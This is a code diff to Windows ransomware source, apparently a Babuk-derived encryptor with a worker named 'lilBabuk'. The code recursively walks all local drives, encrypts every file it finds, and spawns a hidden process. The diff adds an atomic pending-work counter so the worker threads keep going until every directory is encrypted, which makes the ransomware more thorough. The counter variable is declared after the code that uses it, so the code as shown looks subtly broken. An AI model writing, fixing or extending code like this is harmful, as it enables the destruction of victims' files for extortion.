@@ -559,6 +559,7 @@ void find_files_recursive(LPCWSTR dirPath)
                     }
                 }
                 else if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+                    InterlockedIncrement(&g_pend);
                     while (_que_push(&que_p, localDir, TRUE) == 0) {
                         INT ie = 0;
                         while (WCHAR* pp = _que_pop(&que_h, FALSE, &ie)) { _encrypt_file(pp); _hfree(pp); }
@@ -624,6 +625,7 @@ void find_paths_recursive(LPWSTR dirPath)
                     find_paths_recursive(localDir);
                 }
                 else if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+                    InterlockedIncrement(&g_pend);
                     while (_que_push(&que_p, localDir, TRUE) == 0) {
                         INT ie = 0;
                         while (WCHAR* pp = _que_pop(&que_h, FALSE, &ie)) { _encrypt_file(pp); _hfree(pp); }
@@ -649,6 +651,7 @@ void find_paths_recursive(LPWSTR dirPath)
     }
 }
 
+static volatile LONG g_pend;
 DWORD WINAPI lilBabuk(LPVOID lpData) {
     INT iError = 0;
     WCHAR* path = 0;
@@ -657,8 +660,9 @@ DWORD WINAPI lilBabuk(LPVOID lpData) {
             if ((path = _que_pop(&que_p, FALSE, &iError)) != 0) {
                 find_files_recursive(path);
                 _hfree(path);
+                InterlockedDecrement(&g_pend);
             }
-            else if (iError != QUEUE_ERR_TIMEOUT) break;
+            else if (InterlockedCompareExchange(&g_pend, 0, 0) == 0) break;
 
             for (DWORD b2 = 0; b2 < g_npools; b2++) {
             while ((path = _que_pop(&que_f[b2], FALSE, &iError)) != 0) {
@@ -1056,10 +1060,12 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
       if (CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } }
 
         end:;
+            InterlockedIncrement(&g_pend);
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 if (i == 0) { Sleep(1500); DWORD d2 = GetLogicalDrives(); for (WCHAR dk = L'A'; dk <= L'Z'; ++dk) { if (d2 & 1) { WCHAR b2[8]; lstrcpyW(b2, L"\\\\?\\"); lstrcpyW(b2 + 5, L":"); b2[4] = dk; DWORD ty = GetDriveTypeW(b2); if (ty != DRIVE_CDROM && ty != DRIVE_REMOTE) find_files_recursive(b2); } d2 >>= 1; } }
                 _que_push(&que_p, 0, TRUE);
             }
+            InterlockedDecrement(&g_pend);
             WaitForMultipleObjects(dwNumberOfThreadsDivideBy2, hP_Threads, TRUE, INFINITE);
 
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
